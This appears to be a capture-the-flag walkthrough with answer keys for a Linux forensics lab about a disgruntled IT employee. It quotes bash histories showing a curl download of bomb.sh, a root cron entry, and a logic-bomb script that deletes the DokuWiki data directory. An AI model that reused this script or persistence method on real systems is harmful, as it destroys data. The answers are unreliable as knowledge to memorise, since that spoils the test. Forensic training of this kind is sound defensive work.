@@ -1,0 +1,181 @@
+Disgruntled
+
+Use your Linux forensics knowledge to investigate an incident.
+
+10.10.34.226
+
+-------------
+
+Hey, kid! Good, you’re here!
+
+Not sure if you’ve seen the news, but an employee from the IT department of one of our clients (CyberT) got arrested by the police. The guy was running a successful phishing operation as a side gig.
+
+CyberT wants us to check if this person has done anything malicious to any of their assets. Get set up, grab a cup of coffee, and meet me in the conference room.
+
+
+
+
+Task 3 - Nothing Suspicious... So far
+
+Here’s the machine our disgruntled IT user last worked on. Check if there’s anything our client needs to be worried about.
+
+My advice: Look at the privileged commands that were run. That should get you started.
+
+
+The user installed a package on the machine using elevated privileges. According to the logs, what is the full COMMAND?
+
+
+```
+/home/cybert# cat .bash_history 
+ls -al
+exit
+ls -la
+cat .bash_history
+exit
+sudo apt install dokuwiki
+sudo rm /var/lib/dpkg/lock
+sudo dpkg --configure -a
+sudo lsof /var/lib/dpkg/lock
+sudo lsof /var/lib/dpkg/lock-frontend
+sudo rm /var/lib/dpkg/lock-frontend 
+sudo dpkg --configure -a
+sudo apt install dokuwiki
+chown www-data:www-data /usr/share/dokuwiki
+sudo chown www-data:www-data /usr/share/dokuwiki
+chown www-data:www-data /usr/share/dokuwiki/* -R
+sudo chown www-data:www-data /usr/share/dokuwiki/* -R
+chown www-data:www-data /var/lib/dokuwiki
+sudo chown www-data:www-data /var/lib/dokuwiki
+chown www-data:www-data /var/lib/dokuwiki/* -R
+sudo chown www-data:www-data /var/lib/dokuwiki/* -R
+ln -s /var/lib/dokuwiki/data /usr/share/dokuwiki/data
+sudo ln -s /var/lib/dokuwiki/data /usr/share/dokuwiki/data
+ln -s /etc/dokuwiki/license.php /usr/share/dokuwiki/conf/license.php
+sudo ln -s /etc/dokuwiki/license.php /usr/share/dokuwiki/conf/license.php
+nano /etc/apache2/sites-available/dokuwiki.conf
+sudo nano /etc/apache2/sites-available/dokuwiki.conf
+a2ensite dokuwiki
+sudo a2ensite dokuwiki
+systemctl reload apache2
+sudo systemctl reload apache2
+sudo adduser it-admin
+sudo visudo
+su it-admin
+exit
+sudo passwd root
+su root
+exit
+su root
+nano /etc/ssh/sshd_config 
+sudo nano /etc/ssh/sshd_config 
+service sshd restart
+sudo service sshd restart
+su root
+exit
+
+/home/it-admin# cat .bash_history 
+whoami
+curl 10.10.158.38:8080/bomb.sh --output bomb.sh
+ls
+ls -la
+cd ~/
+curl 10.10.158.38:8080/bomb.sh --output bomb.sh
+sudo vi bomb.sh
+ls
+rm bomb.sh
+sudo nano /etc/crontab
+exit
+
+
+cat /etc/crontab
+# /etc/crontab: system-wide crontab
+# Unlike any other crontab you don't have to run the `crontab'
+# command to install the new version when you edit this file
+# and files in /etc/cron.d. These files also have username fields,
+# that none of the other crontabs do.
+
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+# m h dom mon dow user	command
+17 *	* * *	root    cd / && run-parts --report /etc/cron.hourly
+25 6	* * *	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+47 6	* * 7	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.weekly )
+52 6	1 * *	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.monthly )
+0 8	* * *	root	/bin/os-update.sh
+#
+
+
+/home/it-admin# cat /bin/os-update.sh
+# 2022-06-05 - Initial version
+# 2022-10-11 - Fixed bug
+# 2022-10-15 - Changed from 30 days to 90 days
+OUTPUT=`last -n 1 it-admin -s "-90days" | head -n 1`
+if [ -z "$OUTPUT" ]; then
+        rm -r /var/lib/dokuwiki
+        echo -e "I TOLD YOU YOU'LL REGRET THIS!!! GOOD RIDDANCE!!! HAHAHAHA\n-mistermeist3r" > /goodbye.txt
+fi
+```
+
+Answer: `/usr/bin/apt install dokuwiki`
+
+What was the present working directory (PWD) when the previous command was run?
+Answer: `/home/cybert`
+
+Task 4 - Let’s see if you did anything bad
+Which user was created after the package from the previous task was installed?
+Answer: `it-admin`
+
+
+A user was then later given sudo priveleges. When was the sudoers file updated? (Format: Month Day HH:MM:SS)
+
+```
+stat /etc/sudoers
+  File: /etc/sudoers
+  Size: 807       	Blocks: 8          IO Block: 4096   regular file
+Device: 10302h/66306d	Inode: 55419       Links: 1
+Access: (0440/-r--r-----)  Uid: (    0/    root)   Gid: (    0/    root)
+Access: 2025-08-14 17:14:44.743999980 +0000
+Modify: 2022-12-28 06:27:45.717125559 +0000
+Change: 2025-02-21 18:02:57.052399260 +0000
+ Birth: -
+
+
+cat /var/log/auth.log.1 | grep visudo
+Dec 22 07:58:24 ip-10-10-158-38 sudo:   ubuntu : TTY=pts/0 ; PWD=/home/ubuntu ; USER=root ; COMMAND=/usr/sbin/visudo
+Dec 28 06:27:34 ip-10-10-168-55 sudo:   cybert : TTY=pts/0 ; PWD=/home/cybert ; USER=root ; COMMAND=/usr/sbin/visudo
+```
+
+Even though the file was actually modified - saved - on Dec 28 06:27:45, the expected answer is Dec 28 06:27:34, the time of the `visudo` command being called by the attacker. 
+
+Answer: `Dec 28 06:27:34`
+
+
+A script file was opened using the "vi" text editor. What is the name of this file?
+
+Answer: bomb.sh
+
+
+Task 5 - Bomb has been planted. But when and where?
+
+What is the command used that created the file bomb.sh?
+Answer: `curl 10.10.158.38:8080/bomb.sh --output bomb.sh`
+
+The file was renamed and moved to a different directory. What is the full path of this file now?
+
+Answer: `/bin/os-update.sh`
+
+When was the file from the previous question last modified? (Format: Month Day HH:MM)
+
+Answer: `Dec 28 06:29`
+
+What is the name of the file that will get created when the file from the first question executes?
+
+Answer: `goodbye.txt`
+
+Task 6 - Following the Fuse
+
+At what time will the malicious file trigger? (Format: HH:MM AM/PM)
+
+Answer: `08:00 AM`
+
